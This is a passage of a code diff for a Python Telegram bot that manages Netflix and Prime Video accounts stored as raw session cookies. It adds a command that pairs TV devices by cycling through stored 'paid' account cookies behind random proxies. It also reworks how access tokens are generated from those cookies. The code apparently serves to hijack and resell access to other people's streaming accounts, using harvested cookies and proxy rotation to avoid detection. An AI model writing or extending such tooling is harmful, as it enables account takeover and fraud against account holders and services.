+    await msg.edit_text(f"Could not activate Prime TV <code>{code}</code>.", parse_mode=ParseMode.HTML)
+
+
+async def cmd_nftv(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    if not auth_ok(update):
+        return
+    if not context.args:
+        await update.message.reply_text("Usage: <code>/nftv CODE8</code>", parse_mode=ParseMode.HTML)
+        return
+    code = re.sub(r"\D", "", context.args[0])
+    if len(code) != 8:
+        await update.message.reply_text("Netflix TV code must be 8 digits.")
+        return
+    store: MediaStore = context.bot_data["store"]
+    rows_data = list(store.list_all_nf())
+    if not rows_data:
+        await update.message.reply_text("No paid Netflix accounts available.")
+        return
+    msg = await update.message.reply_text(f"Activating Netflix TV <code>{code}</code>...", parse_mode=ParseMode.HTML)
+    proxies = load_proxies()
+    loop = asyncio.get_running_loop()
+    random.shuffle(rows_data)
+    for row in rows_data:
+        proxy = random.choice(proxies) if proxies else None
+        res = await loop.run_in_executor(None, pair_nf_tv_sync, row["raw_cookie"], code, proxy)
+        if res.get("success"):
+            await msg.edit_text(
+                f"<b>Netflix TV Activated</b>\n• Code: <code>{code}</code>\n• Account: #{row['id']} ({html.escape(row['email'])})",
+                parse_mode=ParseMode.HTML,
+            )
+            return
+    await msg.edit_text(f"Could not activate Netflix TV <code>{code}</code>.", parse_mode=ParseMode.HTML)
 
 
 async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
@@ -1055,28 +1272,11 @@ async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE) ->
         files = [upload_path]
 
     if not files:
-        await status_msg.edit_text("No cookie files inside upload.")
+        await status_msg.edit_text("No cookie files found inside upload.")
         return
 
     queue: ThreadedMediaQueue = context.bot_data["queue"]
     await queue.enqueue(QueueJob(chat_id=update.effective_chat.id, message_id=status_msg.message_id, files=files))
-
-
-async def _ensure_fresh_nf_row(store: MediaStore, row: sqlite3.Row) -> sqlite3.Row:
-    if is_nftoken_expired(row["nftoken_expires_unix"], row["nftoken"]):
-        jar = parse_netscape_dict(row["raw_cookie"])
-        tok_data, _ = generate_nftoken_sync(jar, attempts=2)
-        if tok_data:
-            store.update_nf_token(
-                int(row["id"]),
-                tok_data["token"],
-                tok_data["expires_utc"],
-                int(tok_data["expires_unix"]),
-            )
-            refreshed = store.get_account("nf", int(row["id"]))
-            if refreshed:
-                return refreshed
-    return row
 
 
 async def handle_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
@@ -1115,31 +1315,43 @@ async def handle_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) ->
             await q.edit_message_text("Account not found.")
             return
         if kind == "nf":
-            row = await _ensure_fresh_nf_row(store, row)
-            links = build_nftoken_links(row["nftoken"]) if row["nftoken"] else None
+            loop = asyncio.get_running_loop()
+            proxies = load_proxies()
+            tok_info = await loop.run_in_executor(None, resolve_nf_token_info, store, row, proxies, False)
+            row = store.get_account("nf", acc_id) or row
             await q.edit_message_text(
-                fmt_nf_detail(row), reply_markup=kb_detail("nf", acc_id, country, page, links), parse_mode=ParseMode.HTML
+                fmt_nf_detail(row, tok_info),
+                reply_markup=kb_nf_detail(acc_id, country, page, tok_info),
+                parse_mode=ParseMode.HTML,
+                disable_web_page_preview=True,
             )
         else:
             await q.edit_message_text(
-                fmt_prime_detail(row), reply_markup=kb_detail("prime", acc_id, country, page), parse_mode=ParseMode.HTML
+                fmt_prime_detail(row),
+                reply_markup=kb_prime_detail(acc_id, country, page),
+                parse_mode=ParseMode.HTML,
             )
     elif act == "nftok":
         acc_id, country, page = int(parts[1]), parts[2], int(parts[3])
         row = store.get_account("nf", acc_id)
         if not row:
             return
-        jar = parse_netscape_dict(row["raw_cookie"])
-        tok_data, err = generate_nftoken_sync(jar, attempts=2)
-        if tok_data:
-            store.update_nf_token(acc_id, tok_data["token"], tok_data["expires_utc"], int(tok_data["expires_unix"]))
-            row = store.get_account("nf", acc_id) or row
-            links = build_nftoken_links(row["nftoken"])
+        loop = asyncio.get_running_loop()
+        proxies = load_proxies()
+        tok_info = await loop.run_in_executor(None, resolve_nf_token_info, store, row, proxies, True)
+        row = store.get_account("nf", acc_id) or row
+        if tok_info.get("ok"):
             await q.edit_message_text(
-                fmt_nf_detail(row), reply_markup=kb_detail("nf", acc_id, country, page, links), parse_mode=ParseMode.HTML
+                fmt_nf_detail(row, tok_info),
+                reply_markup=kb_nf_detail(acc_id, country, page, tok_info),
+                parse_mode=ParseMode.HTML,
+                disable_web_page_preview=True,
             )
         else:
-            await q.message.reply_text(f"Token refresh failed: <code>{html.escape(err)}</code>", parse_mode=ParseMode.HTML)
+            await q.message.reply_text(
+                f"NFToken error: <code>{html.escape(tok_info.get('error', 'Failed'))}</code>",
+                parse_mode=ParseMode.HTML,
+            )
     elif act == "ck":
         kind, acc_id = parts[1], int(parts[2])
         row = store.get_account(kind, acc_id)
@@ -1168,8 +1380,13 @@ async def post_init(app: Application) -> None:
     app.bot_data["queue"] = queue
 
     await app.bot.set_my_commands(BOT_COMMANDS)
-    if WEBHOOK_URL:
-        await app.bot.set_webhook(url=f"{WEBHOOK_URL}/{WEBHOOK_PATH}", drop_pending_updates=True)
+    endpoint = build_webhook_endpoint()
+    if endpoint:
+        kwargs: Dict[str, Any] = {"url": endpoint, "drop_pending_updates": True}
+        if WEBHOOK_SECRET:
+            kwargs["secret_token"] = WEBHOOK_SECRET
+        await app.bot.set_webhook(**kwargs)
+
     loop = asyncio.get_running_loop()
     await loop.run_in_executor(None, measure_singapore_ping_sync, store)
 
@@ -1183,18 +1400,23 @@ def main() -> None:
     app.add_handler(CommandHandler("primeaccounts", cmd_primeaccounts))
     app.add_handler(CommandHandler("nfaccounts", cmd_nfaccounts))
     app.add_handler(CommandHandler("primetv", cmd_primetv))
+    app.add_handler(CommandHandler("nftv", cmd_nftv))
     app.add_handler(CommandHandler("clearfree", cmd_clearfree))
     app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
     app.add_handler(CallbackQueryHandler(handle_callback))
 
-    if WEBHOOK_URL:
-        app.run_webhook(
-            listen="0.0.0.0",
-            port=PORT,
-            url_path=WEBHOOK_PATH,
-            webhook_url=f"{WEBHOOK_URL}/{WEBHOOK_PATH}",
-            drop_pending_updates=True,
-        )
+    endpoint = build_webhook_endpoint()
+    if endpoint:
+        kwargs: Dict[str, Any] = {
+            "listen": "0.0.0.0",
+            "port": PORT,
+            "url_path": WEBHOOK_PATH,
+            "webhook_url": endpoint,
+            "drop_pending_updates": True,
+        }
+        if WEBHOOK_SECRET:
+            kwargs["secret_token"] = WEBHOOK_SECRET
+        app.run_webhook(**kwargs)
     else:
         app.run_polling(drop_pending_updates=True)
 
